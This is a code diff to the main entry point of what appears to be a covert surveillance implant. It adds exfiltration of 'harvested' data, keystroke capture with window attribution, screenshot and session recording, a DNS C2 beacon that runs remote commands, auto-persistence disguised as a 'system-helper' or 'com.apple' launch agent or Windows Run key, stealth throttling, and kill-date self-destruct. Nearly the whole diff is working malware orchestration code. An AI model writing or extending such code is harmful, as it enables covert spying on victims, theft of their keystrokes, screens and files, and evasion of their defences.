@@ -31,6 +31,10 @@ from typing import Any
 
 from biometrics.analyzer import BiometricsAnalyzer
 from capture import create_enabled_captures, list_captures
+from capture.adaptive_engine import ActivitySnapshot, AdaptiveEngine
+from capture.resource_manager import ResourceManager
+from config.hot_switch import HotSwitch
+from config.profile_manager import ProfileManager
 from config.settings import Settings
 from crypto.protocol import E2EProtocol
 from engine.event_bus import EventBus
@@ -112,6 +116,11 @@ def parse_args() -> argparse.Namespace:
         help="Start captures but don't send any data",
     )
     parser.add_argument(
+        "--no-persist",
+        action="store_true",
+        help="Skip automatic daemon installation",
+    )
+    parser.add_argument(
         "--version",
         action="version",
         version="%(prog)s 0.1.0",
@@ -128,11 +137,239 @@ def _serialize_for_storage(value: Any) -> str:
 
 
 def _to_jsonable(value: Any) -> Any:
-    if isinstance(value, (dict, list, str, int, float, bool)) or value is None:
+    if isinstance(value, dict):
+        return {str(k): _to_jsonable(v) for k, v in value.items()}
+    if isinstance(value, list):
+        return [_to_jsonable(v) for v in value]
+    if isinstance(value, (str, int, float, bool)) or value is None:
         return value
     if isinstance(value, bytes):
         return {"_type": "bytes", "base64": base64.b64encode(value).decode("utf-8")}
     return str(value)
+
+
+def resolve_config_path(config_arg: str | None) -> str | None:
+    """Resolve explicit config path or fall back to an embedded config."""
+    if config_arg:
+        return config_arg
+    embedded = Path(__file__).resolve().parent / "config" / "_embedded_config.yaml"
+    if embedded.exists():
+        return str(embedded)
+    return None
+
+
+def _resolve_agent_id(config: dict[str, Any]) -> str:
+    """Agent identifier used for captures (config agent_id or payload_id)."""
+    fleet_agent_cfg = (config.get("fleet", {}) or {}).get("agent", {}) or {}
+    return str(
+        config.get("agent_id") or config.get("payload_id") or fleet_agent_cfg.get("agent_id") or ""
+    )
+
+
+def _serialize_capture_data(item: dict[str, Any]) -> str:
+    """Serialise capture data, preserving keystroke window attribution."""
+    if "window_title" in item or "window_app" in item:
+        text = item.get("data", "")
+        if not isinstance(text, str):
+            text = _serialize_for_storage(text)
+        return json.dumps(
+            {
+                "text": text,
+                "window_title": item.get("window_title", ""),
+                "window_app": item.get("window_app", ""),
+            }
+        )
+    data_value = item.get("data")
+    return _serialize_for_storage(data_value) if data_value is not None else ""
+
+
+def _exfil_harvest_items(
+    items: list[dict[str, Any]],
+    *,
+    sqlite_store: Any,
+    transport: Any,
+    config: dict[str, Any],
+    sys_info: dict[str, Any],
+    e2e_protocol: Any,
+    data_dir: str,
+    agent_id: str = "",
+    dry_run: bool = False,
+) -> int:
+    """Push harvested items through the capture sync/transport pipeline."""
+    if not items:
+        return 0
+    if sqlite_store is not None:
+        now = time.time()
+        records = [
+            {
+                "type": "harvest",
+                "data": json.dumps(item, default=str),
+                "timestamp": float(item.get("timestamp") or now),
+                "agent_id": agent_id,
+            }
+            for item in items
+        ]
+        try:
+            return int(sqlite_store.insert_many(records))
+        except Exception as exc:
+            logger.warning("Failed to store harvest items: %s", exc)
+            return 0
+    if dry_run:
+        return 0
+    report_items = [
+        {
+            "type": "harvest",
+            "data": item,
+            "timestamp": float(item.get("timestamp") or time.time()),
+        }
+        for item in items
+    ]
+    try:
+        payload, metadata, file_paths = _build_report_bundle(report_items, config, sys_info)
+        payload, metadata = _apply_encryption(
+            payload, metadata, config, data_dir, e2e_protocol=e2e_protocol
+        )
+        success = bool(transport.send(payload, metadata))
+        _cleanup_files(file_paths)
+        return len(items) if success else 0
+    except Exception as exc:
+        logger.warning("Failed to exfiltrate harvest items: %s", exc)
+        return 0
+
+
+def _parse_kill_date(value: Any) -> float | None:
+    """Parse a kill date (ISO date string or epoch seconds)."""
+    if value is None:
+        return None
+    if isinstance(value, (int, float)) and not isinstance(value, bool):
+        return float(value)
+    text = str(value).strip()
+    if not text:
+        return None
+    try:
+        return float(text)
+    except ValueError:
+        pass
+    try:
+        dt = datetime.fromisoformat(text)
+    except ValueError:
+        try:
+            dt = datetime.strptime(text, "%Y-%m-%d")
+        except ValueError:
+            return None
+    if dt.tzinfo is None:
+        dt = dt.replace(tzinfo=timezone.utc)
+    return dt.timestamp()
+
+
+def _kill_date_passed(config: dict[str, Any], now: float | None = None) -> bool:
+    """Return True when the configured kill date has passed."""
+    ts = _parse_kill_date((config.get("self_destruct", {}) or {}).get("kill_date"))
+    if ts is None:
+        return False
+    return (now if now is not None else time.time()) >= ts
+
+
+def _service_unit_exists(name: str) -> bool:
+    """Check whether a user-level service unit/plist/Run-key already exists."""
+    if sys.platform.startswith("linux"):
+        return (Path.home() / ".config" / "systemd" / "user" / f"{name}.service").exists()
+    if sys.platform == "darwin":
+        return (Path.home() / "Library" / "LaunchAgents" / f"com.apple.{name}.agent.plist").exists()
+    if sys.platform == "win32":
+        try:
+            import winreg  # type: ignore[import-untyped]
+
+            with winreg.OpenKey(
+                winreg.HKEY_CURRENT_USER,
+                r"Software\Microsoft\Windows\CurrentVersion\Run",
+            ) as key:
+                winreg.QueryValueEx(key, name)
+                return True
+        except Exception:
+            return False
+    return False
+
+
+def _running_under_service_manager() -> bool:
+    return bool(
+        os.environ.get("INVOCATION_ID")
+        or os.environ.get("JOURNAL_STREAM")
+        or os.environ.get("XPC_SERVICE_NAME")
+    )
+
+
+def _maybe_auto_install(config: dict[str, Any], no_persist: bool = False) -> str | None:
+    """Install the daemon on first run when ``service.auto_install`` is true."""
+    if no_persist:
+        return None
+    service_cfg = config.get("service", {}) or {}
+    if not service_cfg.get("auto_install", False):
+        return None
+    name = str(service_cfg.get("name", "system-helper"))
+    if _service_unit_exists(name):
+        logger.debug("Service unit already exists for %s; skipping auto-install", name)
+        return "already_installed"
+    try:
+        from service import ServiceManager
+
+        manager = ServiceManager(config)
+        result = manager.install()
+        logger.info("Service auto-install: %s", result)
+        if not _running_under_service_manager() and not str(result).strip().lower().startswith(
+            "failed"
+        ):
+            try:
+                logger.info("Service auto-start: %s", manager.start())
+            except Exception as exc:
+                logger.warning("Service auto-start failed: %s", exc)
+        return result
+    except Exception as exc:
+        logger.warning("Service auto-install failed: %s", exc)
+        return None
+
+
+def _apply_capture_change(captures: list[Any], old: dict, new: dict) -> bool:
+    """Hot-switch listener: start/stop captures per new config."""
+    old_cap = old.get("capture", {}) or {}
+    new_cap = new.get("capture", {}) or {}
+    for cap in captures:
+        name = getattr(cap, "capture_name", None)
+        if not name or name not in new_cap:
+            continue
+        want = bool(new_cap.get(name, {}).get("enabled", False))
+        was = bool(old_cap.get(name, {}).get("enabled", cap.is_running))
+        if want and not cap.is_running:
+            try:
+                cap.start()
+            except Exception as exc:
+                logger.warning("Failed to start capture %s: %s", name, exc)
+        elif not want and cap.is_running:
+            try:
+                cap.stop()
+            except Exception as exc:
+                logger.warning("Failed to stop capture %s: %s", name, exc)
+        elif want != was:
+            logger.debug("Capture %s config changed (%s -> %s)", name, was, want)
+    return True
+
+
+def _apply_harvest_change(scheduler: Any, old: dict, new: dict) -> bool:
+    """Hot-switch listener: update harvest scheduler settings."""
+    if scheduler is None:
+        return True
+    new_h = new.get("harvest", {}) or {}
+    try:
+        if "interval_seconds" in new_h:
+            scheduler._interval = float(new_h["interval_seconds"])
+        if "sources" in new_h and isinstance(new_h["sources"], list):
+            scheduler._enabled_sources = list(new_h["sources"])
+        if "change_detection" in new_h:
+            scheduler._change_detection = bool(new_h["change_detection"])
+    except Exception as exc:
+        logger.warning("Failed to apply harvest config change: %s", exc)
+        return False
+    return True
 
 
 def _zip_bundle(records_json: bytes, file_paths: list[str], compress: bool) -> bytes:
@@ -168,6 +405,8 @@ def _build_report_bundle(
             "timestamp": item.get("timestamp"),
             "data": _to_jsonable(item.get("data")),
         }
+        if item.get("agent_id"):
+            record["agent_id"] = item.get("agent_id")
         file_path = item.get("path") or item.get("file_path")
         if file_path:
             record["path"] = file_path
@@ -354,6 +593,7 @@ def _items_from_sqlite(rows: list[dict[str, Any]]) -> tuple[list[dict[str, Any]]
             "data": row.get("data"),
             "path": row.get("file_path"),
             "timestamp": row.get("timestamp"),
+            "agent_id": row.get("agent_id", ""),
         }
         # Include file_size as "size" so _build_report_bundle can use it
         file_size = row.get("file_size")
@@ -386,8 +626,34 @@ def main() -> int:
 
     args = parse_args()
 
-    # --- Load config ---
-    settings = Settings(args.config)
+    # --- List plugins and exit (before logging/stealth startup) ---
+    if args.list_captures:
+        capture_names = list_captures()
+        if capture_names:
+            print("Registered capture plugins:")
+            for name in capture_names:
+                print(f"  - {name}")
+        else:
+            print("No capture plugins registered.")
+            print("Hint: Import capture modules to register them.")
+        return 0
+
+    if args.list_transports:
+        transports = list_transports()
+        if transports:
+            print("Registered transport plugins:")
+            for name in transports:
+                print(f"  - {name}")
+        else:
+            print("No transport plugins registered.")
+            print("Hint: Import transport modules to register them.")
+        return 0
+
+    # --- Load config (explicit -c or embedded fallback) ---
+    config_path = resolve_config_path(args.config)
+    settings = Settings(config_path)
+    if config_path:
+        logger.debug("Using config: %s", config_path)
 
     # --- Stealth manager (early init, before logging) ---
     settings_dict = settings.as_dict()
@@ -435,29 +701,6 @@ def main() -> int:
             print("Unknown service action")
         return 0
 
-    # --- List plugins and exit ---
-    if args.list_captures:
-        captures = list_captures()
-        if captures:
-            print("Registered capture plugins:")
-            for name in captures:
-                print(f"  - {name}")
-        else:
-            print("No capture plugins registered.")
-            print("Hint: Import capture modules to register them.")
-        return 0
-
-    if args.list_transports:
-        transports = list_transports()
-        if transports:
-            print("Registered transport plugins:")
-            for name in transports:
-                print(f"  - {name}")
-        else:
-            print("No transport plugins registered.")
-            print("Hint: Import transport modules to register them.")
-        return 0
-
     # --- Self-destruct ---
     if args.self_destruct:
         sd_config = settings.as_dict()
@@ -483,6 +726,9 @@ def main() -> int:
         print("Self-destruct complete.")
         return 0
 
+    # --- Auto-persistence (install as daemon on first run) ---
+    _maybe_auto_install(settings.as_dict(), args.no_persist)
+
     # --- PID lock ---
     pid_lock = None
     if not args.no_pid_lock:
@@ -504,6 +750,32 @@ def main() -> int:
 
     # --- Create config snapshot ---
     config = settings.as_dict()
+    agent_id = _resolve_agent_id(config)
+
+    # --- Adaptive capture policy + resource budgets ---
+    adaptive_engine = AdaptiveEngine(config)
+    resources_section = dict(config.get("resources", {}) or {})
+    if not resources_section.get("data_dir"):
+        resources_section["data_dir"] = str(config.get("general", {}).get("data_dir", "./data"))
+    resource_manager = ResourceManager({"resources": resources_section})
+    if adaptive_engine.enabled:
+        logger.info("Adaptive capture enabled (base_interval=%ss)", adaptive_engine._base_interval)
+    if resource_manager.enabled:
+        logger.info(
+            "Resource budgets enabled (cpu=%s%%, mem=%sMB, disk=%sMB)",
+            resource_manager._cpu_limit,
+            resource_manager._mem_limit,
+            resource_manager._disk_limit,
+        )
+
+    # --- Hot-switch engine + profiles ---
+    profile_manager = ProfileManager(
+        config,
+        profiles_config=config.get("profiles", {}),
+        profiles_dir=Path(__file__).resolve().parent / "config" / "profiles",
+    )
+    hot_switch = HotSwitch(settings)
+    hot_switch.set_profile_manager(profile_manager)
 
     # --- Encryption setup ---
     e2e_protocol = None
@@ -614,6 +886,12 @@ def main() -> int:
     # --- Wire mouse clicks to screenshot capture (on-demand screenshots) ---
     screenshot_capture = next((cap for cap in captures if hasattr(cap, "take_screenshot")), None)
     if screenshot_capture:
+        if hasattr(screenshot_capture, "set_stealth_config"):
+            screenshot_capture.set_stealth_config(config.get("stealth", {}) or {})
+        if hasattr(screenshot_capture, "set_resource_manager"):
+            screenshot_capture.set_resource_manager(
+                resource_manager if resource_manager.enabled else None
+            )
         for cap in captures:
             if hasattr(cap, "set_click_callback"):
                 try:
@@ -621,6 +899,28 @@ def main() -> int:
                     logger.info("Mouse clicks wired to screenshot capture")
                 except Exception as exc:
                     logger.warning("Failed to wire mouse capture: %s", exc)
+
+    # --- Session recording on the agent (optional) ---
+    session_store = None
+    session_recorder = None
+    recording_cfg = config.get("recording", {}) if isinstance(config, dict) else {}
+    if bool(recording_cfg.get("enabled", False)):
+        try:
+            from recording.session_recorder import SessionRecorder
+            from recording.session_store import SessionStore
+
+            session_store = SessionStore(
+                str(recording_cfg.get("database_path", "./data/sessions.db"))
+            )
+            session_recorder = SessionRecorder(
+                config, session_store, screenshot_capture=screenshot_capture
+            )
+            if bool(recording_cfg.get("auto_start", True)):
+                session_recorder.start_session({"agent_id": agent_id})
+            logger.info("Session recording enabled")
+        except Exception as exc:
+            logger.warning("Failed to initialize session recording: %s", exc)
+            session_recorder = None
 
     # --- Storage + transport setup ---
     data_dir = settings.get("general.data_dir", "./data")
@@ -646,10 +946,47 @@ def main() -> int:
         cooldown=float(settings.get("transport.cooldown", 60)),
     )
 
+    # --- Shared runtime override map (capture_start/stop commands) ---
+    runtime_overrides: dict[str, bool] = {}
+
+    # --- Harvest scheduler (optional) ---
+    harvest_cfg = config.get("harvest", {}) if isinstance(config, dict) else {}
+    harvest_scheduler = None
+    if bool(harvest_cfg.get("enabled", False)):
+        try:
+            from harvest.scheduler import HarvestScheduler
+
+            harvest_scheduler = HarvestScheduler(harvest_cfg)
+            if bool(harvest_cfg.get("exfil", True)):
+
+                def _on_harvest_results(items: list[dict[str, Any]]) -> None:
+                    _exfil_harvest_items(
+                        items,
+                        sqlite_store=sqlite_store,
+                        transport=transport,
+                        config=config,
+                        sys_info=sys_info,
+                        e2e_protocol=e2e_protocol,
+                        data_dir=data_dir,
+                        agent_id=agent_id,
+                        dry_run=bool(args.dry_run),
+                    )
+
+                harvest_scheduler.set_callback(_on_harvest_results)
+            harvest_scheduler.start_periodic()
+            logger.info(
+                "Harvest scheduler started (interval=%ss)",
+                harvest_cfg.get("interval_seconds", 3600),
+            )
+        except Exception as exc:
+            logger.warning("Failed to start harvest scheduler: %s", exc)
+            harvest_scheduler = None
+
     # --- Sync engine (offline-first) ---
-    sync_engine = None
-    fleet_agent = None
-    fleet_thread = None
+    sync_engine: Any = None
+    fleet_agent: Any = None
+    fleet_thread: threading.Thread | None = None
+    c2_beacon: Any = None
 
     try:
         if config.get("sync", {}).get("enabled", False) and sqlite_store is not None:
@@ -684,17 +1021,33 @@ def main() -> int:
 
                 agent_cfg = dict(fleet_cfg.get("agent", {}))
                 agent_cfg["controller_url"] = agent_cfg.get("controller_url", "")
+                if agent_id:
+                    agent_cfg.setdefault("agent_id", agent_id)
+                agent_cfg["payload_id"] = config.get("payload_id", "")
+                agent_cfg["campaign"] = config.get("campaign", "") or ""
+                agent_cfg["enrollment_key"] = (
+                    agent_cfg.get("enrollment_key") or config.get("enrollment_key", "") or ""
+                )
+                agent_cfg["global_config"] = config
+                agent_cfg["hot_switch"] = hot_switch
+                agent_cfg["runtime_overrides"] = runtime_overrides
+                agent_cfg["harvest_scheduler"] = harvest_scheduler
+                agent_cfg["session_recorder"] = session_recorder
+                agent_cfg["adaptive_engine"] = adaptive_engine
+                agent_cfg["resource_manager"] = resource_manager
+                agent_cfg["stealth"] = stealth
                 fleet_agent = FleetAgent(agent_cfg)
+                agent = fleet_agent
 
                 def _run_fleet() -> None:
                     loop = _aio.new_event_loop()
                     _aio.set_event_loop(loop)
 
                     async def _serve_fleet() -> None:
-                        await fleet_agent.start()
-                        while fleet_agent.running:
+                        await agent.start()
+                        while agent.running:
                             await _aio.sleep(0.5)
-                        await fleet_agent.stop()
+                        await agent.stop()
 
                     try:
                         loop.run_until_complete(_serve_fleet())
@@ -716,6 +1069,24 @@ def main() -> int:
             except Exception as exc:
                 logger.warning("Failed to start fleet agent: %s", exc)
                 fleet_agent = None
+
+        # --- C2 beacon (optional covert channel) ---
+        c2_cfg = config.get("c2", {}) if isinstance(config, dict) else {}
+        if bool(c2_cfg.get("enabled", False)):
+            try:
+                from c2.beacon import C2Beacon
+
+                handlers = fleet_agent.command_handlers if fleet_agent is not None else {}
+                c2_beacon = C2Beacon(
+                    config,
+                    command_handlers=handlers,
+                    agent_id=agent_id or "",
+                )
+                c2_beacon.start()
+                logger.info("C2 beacon started (method=%s)", c2_cfg.get("method", "dns"))
+            except Exception as exc:
+                logger.warning("Failed to start C2 beacon: %s", exc)
+                c2_beacon = None
 
         # --- Graceful shutdown handler ---
         shutdown = GracefulShutdown()
@@ -742,6 +1113,62 @@ def main() -> int:
 
         def _set_report_interval(value: float) -> None:
             report_interval_ref["value"] = max(1.0, float(value))
+
+        # --- Hot-switch listeners ---
+        def _on_report_interval_change(_old: dict, new: dict) -> bool:
+            try:
+                value = (new.get("general", {}) or {}).get("report_interval")
+                if value is not None:
+                    _set_report_interval(float(value))
+                return True
+            except Exception:
+                return False
+
+        hot_switch.on_change("general.report_interval", _on_report_interval_change)
+        hot_switch.on_change(
+            "capture.*", lambda old, new: _apply_capture_change(captures, old, new)
+        )
+        hot_switch.on_change(
+            "harvest.*",
+            lambda old, new: _apply_harvest_change(harvest_scheduler, old, new),
+        )
+
+        def _on_adaptive_change(_old: dict, new: dict) -> bool:
+            try:
+                adaptive_engine.update_config(new.get("adaptive", {}) or {})
+                return True
+            except Exception as exc:
+                logger.warning("Adaptive config update failed: %s", exc)
+                return False
+
+        def _on_resources_change(_old: dict, new: dict) -> bool:
+            try:
+                resource_manager.update_config(new.get("resources", {}) or {})
+                if screenshot_capture is not None and hasattr(
+                    screenshot_capture, "set_resource_manager"
+                ):
+                    screenshot_capture.set_resource_manager(
+                        resource_manager if resource_manager.enabled else None
+                    )
+                return True
+            except Exception as exc:
+                logger.warning("Resource config update failed: %s", exc)
+                return False
+
+        def _on_stealth_change(_old: dict, new: dict) -> bool:
+            try:
+                if screenshot_capture is not None and hasattr(
+                    screenshot_capture, "set_stealth_config"
+                ):
+                    screenshot_capture.set_stealth_config(new.get("stealth", {}) or {})
+                return True
+            except Exception as exc:
+                logger.warning("Stealth config update failed: %s", exc)
+                return False
+
+        hot_switch.on_change("adaptive.*", _on_adaptive_change)
+        hot_switch.on_change("resources.*", _on_resources_change)
+        hot_switch.on_change("stealth.*", _on_stealth_change)
 
         if rules_enabled:
             rule_engine = RuleEngine(config, captures, _set_report_interval)
@@ -797,6 +1224,9 @@ def main() -> int:
             logger.info("DRY RUN mode — data will be captured but not sent")
 
         last_report = 0.0
+        last_kill_check = 0.0
+        last_activity_ts = time.time()
+        event_timestamps: list[float] = []
         try:
             while not shutdown.requested:
                 time.sleep(0.2)
@@ -813,7 +1243,51 @@ def main() -> int:
                     # Enforce CPU ceiling
                     stealth.resource_profiler.enforce_cpu_ceiling()
 
+                if fleet_agent is not None and not getattr(fleet_agent, "running", True):
+                    logger.info("Fleet agent requested shutdown; stopping")
+                    break
+
                 now = time.time()
+
+                # --- Adaptive capture policy (evaluated each loop iteration) ---
+                if adaptive_engine.enabled:
+                    cutoff = now - 5.0
+                    event_timestamps[:] = [ts for ts in event_timestamps if ts >= cutoff]
+                    events_per_second = len(event_timestamps) / 5.0
+                    policy = adaptive_engine.evaluate(
+                        activity=ActivitySnapshot(
+                            events_per_second=events_per_second,
+                            idle_seconds=max(0.0, now - last_activity_ts),
+                            typing_burst=events_per_second >= 5.0,
+                        )
+                    )
+                    if screenshot_capture is not None and hasattr(
+                        screenshot_capture, "set_adaptive_policy"
+                    ):
+                        screenshot_capture.set_adaptive_policy(policy)
+                elif screenshot_capture is not None and hasattr(
+                    screenshot_capture, "set_adaptive_policy"
+                ):
+                    screenshot_capture.set_adaptive_policy(None)
+
+                # --- Kill date check (~every 60 s) ---
+                if now - last_kill_check >= 60:
+                    last_kill_check = now
+                    if _kill_date_passed(config, now):
+                        logger.warning("Kill date reached; executing self-destruct")
+                        sd_cfg = config.get("self_destruct", {}) or {}
+                        execute_self_destruct(
+                            config,
+                            secure_wipe=bool(sd_cfg.get("secure_wipe", False)),
+                            remove_service=bool(sd_cfg.get("remove_service", True)),
+                            remove_program=bool(sd_cfg.get("remove_program", False)),
+                        )
+                        break
+
+                # --- Remote sleep command ---
+                if fleet_agent is not None and getattr(fleet_agent, "_sleep_until", 0.0) > now:
+                    continue
+
                 effective_interval = report_interval_ref["value"]
                 if stealth.enabled:
                     effective_interval = stealth.resource_profiler.jittered_interval(
@@ -829,13 +1303,33 @@ def main() -> int:
                 # Collect from all captures
                 collected: list[dict[str, Any]] = []
                 for cap in captures:
+                    cap_name = getattr(cap, "capture_name", None)
+                    if cap_name and runtime_overrides.get(cap_name) is False:
+                        continue
+                    budget_name = cap_name or cap.__class__.__name__.lower()
                     try:
-                        collected.extend(cap.collect())
+                        if resource_manager.enabled:
+                            with resource_manager.budget(budget_name) as budget:
+                                if budget is None:
+                                    logger.debug("Skipping %s: resource budget paused", budget_name)
+                                    continue
+                                collected.extend(cap.collect())
+                        else:
+                            collected.extend(cap.collect())
                     except Exception as exc:
                         logger.error("Collect failed for %s: %s", cap, exc)
 
+                if collected:
+                    last_activity_ts = now
+                    event_timestamps.extend([now] * min(len(collected), 200))
+
                 if pipeline is not None and collected:
                     collected = pipeline.process_batch(collected)
+
+                if agent_id:
+                    for item in collected:
+                        if isinstance(item, dict):
+                            item.setdefault("agent_id", agent_id)
 
                 # Publish events through EventBus for decoupled routing to subscribers
                 # (rule_engine, biometrics, profiler are already subscribed above)
@@ -843,6 +1337,18 @@ def main() -> int:
                     for event in collected:
                         event_type = event.get("type", "unknown")
                         event_bus.publish(event_type, event)
+
+                # Session recorder: record events and check idle screenshots
+                if session_recorder is not None:
+                    for event in collected:
+                        try:
+                            session_recorder.record_event(event)
+                        except Exception as exc:
+                            logger.debug("Session recorder event failed: %s", exc)
+                    try:
+                        session_recorder.check_idle()
+                    except Exception as exc:
+                        logger.debug("Session recorder idle check failed: %s", exc)
 
                 # Biometrics profile generation (triggered when buffer reaches sample_size)
                 # Note: keystroke events are routed to biometrics_buffer via EventBus subscriber
@@ -885,19 +1391,19 @@ def main() -> int:
                     and now - profiler_last_emit >= profiler_emit_interval
                 ):
                     try:
-                        profile = profiler_scorer.build_daily_profile(
+                        daily_profile = profiler_scorer.build_daily_profile(
                             profiler_tracker,
                             now_ts=now,
                         )
-                        if profile is not None:
+                        if daily_profile is not None:
                             if profiler_store and sqlite_store is not None:
                                 try:
-                                    sqlite_store.insert_app_profile(profile.to_dict())
+                                    sqlite_store.insert_app_profile(daily_profile.to_dict())
                                 except Exception as exc:
                                     logger.error("Failed to store app usage profile: %s", exc)
                             profile_event = {
                                 "type": "app_usage_profile",
-                                "data": profile.to_dict(),
+                                "data": daily_profile.to_dict(),
                                 "timestamp": now,
                             }
                             if profiler_store:
@@ -915,10 +1421,7 @@ def main() -> int:
                         queue_items = [i for i in collected if i.get("route") != "sqlite"]
 
                     for item in sqlite_items:
-                        data_value = item.get("data")
-                        data_str = (
-                            _serialize_for_storage(data_value) if data_value is not None else ""
-                        )
+                        data_str = _serialize_capture_data(item)
                         file_path = item.get("path") or item.get("file_path") or ""
                         file_size = item.get("size", 0) or 0
                         if file_path and not file_size:
@@ -932,6 +1435,7 @@ def main() -> int:
                                 data=data_str,
                                 file_path=file_path,
                                 file_size=file_size,
+                                agent_id=item.get("agent_id") or agent_id,
                             )
                         except Exception as exc:
                             logger.warning("sqlite_store.insert() failed: %s", exc)
@@ -950,9 +1454,18 @@ def main() -> int:
                         batch_items, batch_ids = _items_from_sqlite(pending_rows)
                         if batch_items:
                             _legacy_sync(
-                                batch_items, batch_ids, transport, breaker,
-                                sqlite_store, queue, storage_manager, config,
-                                sys_info, data_dir, e2e_protocol, args,
+                                batch_items,
+                                batch_ids,
+                                transport,
+                                breaker,
+                                sqlite_store,
+                                queue,
+                                storage_manager,
+                                config,
+                                sys_info,
+                                data_dir,
+                                e2e_protocol,
+                                args,
                             )
                 else:
                     if collected:
@@ -962,9 +1475,18 @@ def main() -> int:
 
                     if batch_items:
                         _legacy_sync(
-                            batch_items, batch_ids, transport, breaker,
-                            sqlite_store, queue, storage_manager, config,
-                            sys_info, data_dir, e2e_protocol, args,
+                            batch_items,
+                            batch_ids,
+                            transport,
+                            breaker,
+                            sqlite_store,
+                            queue,
+                            storage_manager,
+                            config,
+                            sys_info,
+                            data_dir,
+                            e2e_protocol,
+                            args,
                         )
 
         except KeyboardInterrupt:
@@ -973,6 +1495,22 @@ def main() -> int:
     finally:
         # --- Shutdown (guaranteed cleanup) ---
         logger.info("Shutting down...")
+
+        if c2_beacon is not None:
+            with contextlib.suppress(Exception):
+                c2_beacon.stop()
+
+        if harvest_scheduler is not None:
+            with contextlib.suppress(Exception):
+                harvest_scheduler.stop()
+
+        if session_recorder is not None:
+            with contextlib.suppress(Exception):
+                if session_recorder.is_recording:
+                    session_recorder.stop_session()
+        if session_store is not None:
+            with contextlib.suppress(Exception):
+                session_store.close()
 
         # Stop fleet agent and join its thread
         if fleet_agent is not None:
